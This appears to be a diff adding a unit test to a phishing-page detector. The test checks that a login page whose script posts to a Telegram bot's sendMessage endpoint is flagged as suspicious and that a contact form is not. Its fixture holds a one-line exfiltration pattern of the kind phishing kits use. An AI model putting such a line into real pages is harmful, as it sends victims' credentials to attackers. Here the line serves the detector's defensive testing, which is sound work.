@@ -291,3 +291,13 @@ test('the younger of page and frame counts', () => {
   );
   assert.match(v.findings.find((f) => f.id === 'domain.very-young')!.message, /new\.invalid/);
 });
+
+test('a login page that writes to a Telegram bot is suspicious, a contact form is not', () => {
+  const scripts = [analyzeScript('fetch("https://api.telegram.org/bot" + key + "/sendMessage")')];
+  const run = (over: Partial<PageSignals>) => {
+    const v = evaluate(input({ page: signals(over), scripts }));
+    return [v.level, v.score];
+  };
+  assert.deepEqual(run({ hasPasswordField: true }), ['suspicious', 40]);
+  assert.deepEqual(run({ text: 'write to us' }), ['safe', 0]);
+});
